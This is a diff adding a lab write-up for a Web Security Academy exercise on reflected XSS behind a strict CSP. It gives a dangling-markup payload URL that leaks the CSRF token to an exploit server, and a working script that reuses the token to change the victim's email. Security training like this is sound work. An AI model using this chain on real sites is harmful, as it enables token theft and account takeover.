@@ -572,3 +572,53 @@ very-long-string@dontwannacry.com.YOUR-EMAIL-ID.web-security-academy.net
 ```
 
 ---
+
+## Cross-site scripting (XSS)
+
+### Reflected XSS protected by very strict CSP, with dangling markup attack
+
+**Methodology:** CSP blocks script execution, but the CSP has no `form-action` directive. Inject a `<button formaction>` that redirects the email-change form to your exploit server. Use `formmethod=get` to leak the CSRF token into the URL, then host a script that reads the token and auto-submits a POST to change the victim's email. (Bypass client-side validation by keeping a valid email prefix + `">`.)
+
+**Payload(s):**
+
+Inject button to capture CSRF via GET (token lands in exploit-server URL):
+```
+https://YOUR-LAB-ID.web-security-academy.net/my-account?email=foo@bar"><button formaction="https://exploit-YOUR-EXPLOIT-SERVER-ID.exploit-server.net/exploit" formmethod="get">Click me</button>
+```
+
+Final exploit-server body (reads csrf from URL, auto-submits email change; else redirects to plant the button):
+```
+<body>
+<script>
+const academyFrontend = "https://your-lab-url.net/";
+const exploitServer = "https://your-exploit-server.net/exploit";
+
+const url = new URL(location);
+const csrf = url.searchParams.get('csrf');
+
+if (csrf) {
+    const form = document.createElement('form');
+    const email = document.createElement('input');
+    const token = document.createElement('input');
+
+    token.name = 'csrf';
+    token.value = csrf;
+
+    email.name = 'email';
+    email.value = 'hacker@evil-user.net';
+
+    form.method = 'post';
+    form.action = `${academyFrontend}my-account/change-email`;
+    form.append(email);
+    form.append(token);
+    document.documentElement.append(form);
+    form.submit();
+
+} else {
+    location = `${academyFrontend}my-account?email=blah@blah%22%3E%3Cbutton+class=button%20formaction=${exploitServer}%20formmethod=get%20type=submit%3EClick%20me%3C/button%3E`;
+}
+</script>
+</body>
+```
+
+---
